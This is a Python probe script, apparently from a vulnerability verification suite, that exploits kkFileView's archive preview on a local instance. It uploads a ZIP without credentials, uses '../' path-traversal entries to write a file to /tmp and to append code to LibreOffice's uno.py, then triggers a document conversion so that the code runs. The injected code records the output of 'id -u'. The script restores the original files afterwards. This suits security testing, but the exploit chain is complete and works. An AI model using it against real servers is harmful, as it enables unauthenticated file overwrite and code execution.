@@ -1,0 +1,267 @@
+#!/usr/bin/python3 -I
+"""Verify probe for the kkFileView archive preview.
+
+Uploads a ZIP through the demo upload endpoint without credentials, asks for
+its preview and reports where the archive's entries ended up. Everything the
+probe creates is removed again before it exits.
+"""
+import base64
+import glob
+import hashlib
+import io
+import json
+import os
+import secrets
+import shutil
+import sys
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+import zipfile
+
+BASE = "http://127.0.0.1:8012"
+UNO = "/opt/libreoffice7.5/program/uno.py"
+TMP = "/tmp"
+
+
+def http(path, data=None, headers=None, timeout=120):
+    req = urllib.request.Request(BASE + path, data=data, headers=headers or {})
+    try:
+        with urllib.request.urlopen(req, timeout=timeout) as r:
+            return r.status, r.read().decode("utf-8", "replace")
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode("utf-8", "replace")
+
+
+def upload(name, blob):
+    boundary = "vs" + secrets.token_hex(12)
+    body = (
+        ("--%s\r\n" % boundary).encode()
+        + ('Content-Disposition: form-data; name="file"; filename="%s"\r\n' % name).encode()
+        + b"Content-Type: application/octet-stream\r\n\r\n"
+        + blob
+        + ("\r\n--%s--\r\n" % boundary).encode()
+    )
+    status, text = http(
+        "/fileUpload",
+        data=body,
+        headers={"Content-Type": "multipart/form-data; boundary=" + boundary},
+    )
+    try:
+        return status == 200 and json.loads(text).get("code") == 0
+    except ValueError:
+        return False
+
+
+def preview(name):
+    url = "%s/demo/%s" % (BASE, name)
+    token = base64.b64encode(url.encode()).decode()
+    return http("/onlinePreview?url=" + urllib.parse.quote(token, safe=""))
+
+
+def make_zip(entries):
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_STORED) as z:
+        for name, data in entries:
+            z.writestr(zipfile.ZipInfo(name), data)
+    return buf.getvalue()
+
+
+def make_odt():
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_STORED) as z:
+        z.writestr(zipfile.ZipInfo("mimetype"), "application/vnd.oasis.opendocument.text")
+        z.writestr(
+            zipfile.ZipInfo("META-INF/manifest.xml"),
+            '<?xml version="1.0" encoding="UTF-8"?>'
+            '<manifest:manifest xmlns:manifest="urn:oasis:names:tc:opendocument:xmlns:manifest:1.0" manifest:version="1.2">'
+            '<manifest:file-entry manifest:full-path="/" manifest:media-type="application/vnd.oasis.opendocument.text"/>'
+            '<manifest:file-entry manifest:full-path="content.xml" manifest:media-type="text/xml"/>'
+            "</manifest:manifest>",
+        )
+        z.writestr(
+            zipfile.ZipInfo("content.xml"),
+            '<?xml version="1.0" encoding="UTF-8"?>'
+            '<office:document-content xmlns:office="urn:oasis:names:tc:opendocument:xmlns:office:1.0" '
+            'xmlns:text="urn:oasis:names:tc:opendocument:xmlns:text:1.0" office:version="1.2">'
+            "<office:body><office:text><text:p>vulnsuite</text:p></office:text></office:body>"
+            "</office:document-content>",
+        )
+    return buf.getvalue()
+
+
+def find(root, filename):
+    for d, _dirs, files in os.walk(root):
+        if filename in files:
+            return os.path.join(d, filename)
+    return None
+
+
+def office_workers():
+    """(pid, python already loaded) for every running soffice.bin."""
+    out = []
+    for pid in os.listdir("/proc"):
+        if not pid.isdigit():
+            continue
+        try:
+            with open("/proc/%s/cmdline" % pid, "rb") as f:
+                argv0 = f.read().split(b"\0")[0]
+            if not argv0.endswith(b"soffice.bin"):
+                continue
+            with open("/proc/%s/maps" % pid) as f:
+                out.append((int(pid), "libpython" in f.read()))
+        except OSError:
+            continue
+    return out
+
+
+def sha(path):
+    with open(path, "rb") as f:
+        return hashlib.sha256(f.read()).hexdigest()
+
+
+def main():
+    homes = glob.glob("/opt/kkFileView-*")
+    if len(homes) != 1:
+        print("status: unexpected installation layout")
+        return 1
+    home = homes[0]
+    version = os.path.basename(home).split("-", 1)[1]
+    filedir = os.path.join(home, "file")
+
+    status, text = http("/index")
+    if status != 200 or "kkFileView" not in text:
+        print("status: unexpected answer %s from /index" % status)
+        return 1
+    print("status: up, kkFileView %s" % version)
+
+    nonce = secrets.token_hex(8)
+    zip_name = "vs-kk-%s.zip" % nonce
+    control_name = "vs-kk-control-%s.txt" % nonce
+    marker = os.path.join(TMP, "vs-kk-marker-%s.txt" % nonce)
+    exec_marker = os.path.join(TMP, "vs-kk-exec-%s.txt" % nonce)
+    up = "../" * 8
+    payload = (
+        "\nimport os as _vs_os\n"
+        "_vs_os.system('id -u > %s; id -un >> %s')\n" % (exec_marker, exec_marker)
+    )
+    uno_backup = os.path.join(TMP, "vs-kk-uno-%s.bak" % nonce)
+    shutil.copy2(UNO, uno_backup)
+    uno_before = sha(UNO)
+    ok = True
+
+    try:
+        archive = make_zip(
+            [
+                (control_name, "control-" + nonce),
+                (up + marker.lstrip("/"), "marker-" + nonce),
+                (up + UNO.lstrip("/"), payload),
+            ]
+        )
+        if not upload(zip_name, archive):
+            print("upload: refused")
+            return 1
+        print("upload: archive accepted without credentials")
+
+        status, text = http("/listFiles")
+        if status != 200 or zip_name not in text:
+            print("listing: uploaded archive not listed")
+            return 1
+
+        status, text = preview(zip_name)
+        control = find(filedir, control_name)
+        if status != 200 or control is None:
+            print("preview: unexpected answer %s, control entry %s" % (status, "present" if control else "missing"))
+            return 1
+        extract_dir = os.path.dirname(control)
+        with open(control) as f:
+            if f.read() != "control-" + nonce:
+                print("preview: control entry has unexpected content")
+                return 1
+        if not os.path.realpath(extract_dir).startswith(os.path.realpath(filedir) + os.sep):
+            print("preview: control entry extracted to an unexpected place")
+            return 1
+        refused = "\u6682\u4e0d\u652f\u6301\u5728\u7ebf\u9884\u89c8" in text
+        print("preview: archive %s, control entry extracted" % ("refused" if refused else "listed"))
+
+        if os.path.exists(marker):
+            with open(marker) as f:
+                content = f.read()
+            outside = not os.path.realpath(marker).startswith(os.path.realpath(filedir) + os.sep)
+            if content == "marker-" + nonce and outside:
+                print("traversal: entry written to %s, outside the file directory" % TMP)
+            else:
+                print("traversal: unexpected marker")
+                ok = False
+        else:
+            print("traversal: entry not written")
+
+        appended = False
+        if sha(UNO) == uno_before:
+            print("uno.py: unchanged")
+        else:
+            with open(UNO) as f:
+                appended = f.read().endswith(payload)
+            print("uno.py: %s" % ("probe code appended" if appended else "changed unexpectedly"))
+            ok = ok and appended
+
+        deadline = time.time() + 60
+        workers = office_workers()
+        while len(workers) < 2 and time.time() < deadline:
+            time.sleep(1)
+            workers = office_workers()
+        fresh = [w for w in workers if not w[1]]
+        rounds = len(workers) if appended and fresh else 1
+        for i in range(rounds):
+            name = "vs-kk-%s-%d.odt" % (nonce, i)
+            if not upload(name, make_odt()):
+                print("convert: document upload refused")
+                return 1
+            status, text = preview(name)
+            pdf = [n for _d, _s, names in os.walk(filedir) for n in names if n.startswith(name[:-4]) and n.endswith(".pdf")]
+            if status != 200 or not pdf:
+                print("convert: document not converted (%s)" % status)
+                return 1
+            deadline = time.time() + 5
+            while appended and fresh and not os.path.exists(exec_marker) and time.time() < deadline:
+                time.sleep(0.25)
+            if os.path.exists(exec_marker):
+                break
+        print("convert: document converted by LibreOffice")
+
+        if not appended:
+            print("exec: nothing appended, nothing to run")
+        elif not fresh:
+            print("exec: skipped, every office worker had loaded uno.py before this run")
+        elif os.path.exists(exec_marker):
+            time.sleep(0.5)
+            with open(exec_marker) as f:
+                print("exec: appended code ran in LibreOffice as %s" % " ".join(f.read().split()))
+        else:
+            print("exec: appended code not run")
+            ok = False
+        return 0 if ok else 1
+    finally:
+        shutil.copy2(uno_backup, UNO)
+        restored = sha(UNO) == uno_before
+        for p in glob.glob(os.path.join(os.path.dirname(UNO), "__pycache__", "uno.*.pyc")):
+            os.remove(p)
+        leftovers = [marker, exec_marker, uno_backup, os.path.join(filedir, "demo", zip_name)]
+        for d, dirs, files in os.walk(filedir, topdown=False):
+            for n in files:
+                if nonce in n or nonce in d:
+                    leftovers.append(os.path.join(d, n))
+            for n in dirs:
+                if nonce in n:
+                    leftovers.append(os.path.join(d, n))
+        for p in leftovers:
+            if os.path.isdir(p):
+                shutil.rmtree(p, ignore_errors=True)
+            elif os.path.exists(p):
+                os.remove(p)
+        print("cleanup: %s" % ("uno.py restored, probe files removed" if restored else "uno.py NOT restored"))
+
+
+if __name__ == "__main__":
+    sys.exit(main())
